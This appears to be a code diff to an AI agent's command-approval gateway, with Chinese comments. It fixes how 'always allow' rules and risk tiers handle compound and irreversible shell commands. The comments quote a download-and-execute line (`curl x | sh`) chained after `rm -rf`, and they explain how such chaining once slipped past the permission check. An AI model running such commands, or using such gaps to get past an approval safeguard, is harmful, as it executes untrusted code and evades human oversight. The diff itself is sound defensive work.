@@ -103,6 +103,7 @@ from .commands import (
     command_length,
     conclusion_for,
     delete_targets,
+    discard_facts,
     destroys_irreversible_state,
     fact_line,
     path_is_under,
@@ -283,7 +284,18 @@ def _classify(command: str, working_directory: str | None
         if action_class != ACTION_CLASS_IRREVERSIBLE \
                 and destroys_irreversible_state(command):
             action_class = ACTION_CLASS_IRREVERSIBLE
-        return severity_for_tier(tier), RULE_DELETE, action_class, tier
+        # 2026-11-28 A 修复：删除分支原来到此就 return，于是
+        # ``rm -rf build/ && curl x | sh`` 的类别只由删除段决定，
+        # 第二段的词典事实（``curl_pipe_shell``）从未参与——卡片说"可恢复"，
+        # 而整条会从网上下载脚本并执行。**键窄于判定，就等于授权宽于授权。**
+        #
+        # 现在把非删除段合进来：只要有一段是词典认得的不可恢复动作，
+        # 整条的 rule 换成 RULE_DISCARD。档位与严重度**不动**——
+        # 那是删除目标的档位，改它就等于谎报删除目标在哪；
+        # 而两个动作在卡片上都列得出来（``card_actions`` 走
+        # ``translate_segments``，从来就不只列第一个）。
+        rule = RULE_DISCARD if discard_facts(command) else RULE_DELETE
+        return severity_for_tier(tier), rule, action_class, tier
 
     # 词典认得的不可恢复动作：`git reset --hard` / `drop table` / `curl | sh`。
     # 闸门原来完全不认它们——用户看到的是"低风险"，词典说的是"找不回来"。
@@ -329,6 +341,28 @@ def assess_tier(tool_name: str, tool_input: Any,
     if tool_name == "Bash" and command:
         return _classify(command, working_directory)[3]
     return TIER_UNKNOWN
+
+
+def _rule_may_allow(record: Any) -> bool:
+    """规则放行的**第二道墙**：现算的严重度 / 目标档位 / 规则类别都还得是低的那一档。
+
+    ``allowrules.rule_key`` 里那道墙问的是"这条命令够不够格**建**规则"；
+    这道问的是"现在这条请求够不够格**放行**"。两道故意不共用判据：
+    键是**当时**按当时那条命令算的，而命中是**以后**的事，中间只要有一环
+    漂移（分类改了、词典加了新词、档位算法换了），只有一道墙就会跟着漂。
+    B0 原则 6 说的是同一件事——不靠上游自觉，靠结构限制。
+
+    2026-11-28 A 修复加上。原来这条路通篇不看严重度，于是
+    「始终允许」可以把一条 critical 也放掉。
+    """
+    if SEVERITY_ORDER.get(getattr(record, "severity", ""), 99) \
+            >= SEVERITY_ORDER["critical"]:
+        return False
+    if getattr(record, "risk_tier", "") == TIER_EXTREME:
+        return False
+    if getattr(record, "rule", "") == RULE_DISCARD:
+        return False
+    return True
 
 
 def _command_of_record(record: Any) -> str:
@@ -2050,10 +2084,20 @@ class ApprovalGateway:
         **irreversible 类永不进表**（那道墙在 ``allowrules.rule_key`` 里），
         所以点十次「始终允许」也只是那一次放行，下一次照旧问。
         这是这个项目已成文的一条：「高风险永远呈现」。
+
+        2026-11-28 A 修复：键改成**动作 + 全部目标（绝对化）+ 工作目录**，
+        并且复合命令建不出键。原来的键只取第一个删除段的第一个目标，
+        于是 ``rm -rf build/`` 点过一次之后，``rm -rf build/ src/`` 与
+        ``rm -rf build/ && curl x | sh`` 都命中规则、静默放行。
         """
         key = rule_key(
             _command_of_record(record),
-            action_class=record.action_class, rule=record.rule)
+            action_class=record.action_class,
+            working_directory=getattr(record.request, "working_directory", None))
+        if key is None:
+            return False
+        if not _rule_may_allow(record):
+            return False
         scope = self._allow_rules.hit(
             key, agent=record.request.agent, session=record.request.session_id)
         if scope is None:
@@ -2109,17 +2153,25 @@ class ApprovalGateway:
             return "unknown"
         key = rule_key(
             _command_of_record(target),
-            action_class=target.action_class, rule=target.rule)
+            action_class=target.action_class,
+            working_directory=getattr(target.request, "working_directory", None))
         if key is None:
-            # 不可恢复类 / 认不出目标：**不记**。调用方照常放行这一次，
-            # 但下次照旧问——那道墙不许一个按钮绕过去。
+            # 不可恢复类 / 认不出目标 / 复合命令：**不记**。调用方照常放行
+            # 这一次，但下次照旧问——那道墙不许一个按钮绕过去。
             self._logger.info(
                 "请求 {} 不够格记规则（类别 {}），只放行这一次",
                 request_id, target.action_class)
             return "resolved"
-        self._allow_rules.grant(
+        recorded = self._allow_rules.grant(
             key, scope, agent=target.request.agent,
             session=target.request.session_id)
+        if not recorded:
+            # 会话作用域却没有 session id：桶键会是 (agent, "")，
+            # 所有无会话的请求共用一条会话规则。不记。
+            self._logger.info(
+                "请求 {} 没有会话 id，{}规则不记，只放行这一次",
+                request_id, scope)
+            return "resolved"
         self._logger.info("记下一条{}规则：{}（请求 {}）", scope,
                           key.describe(), request_id)
         return "resolved"
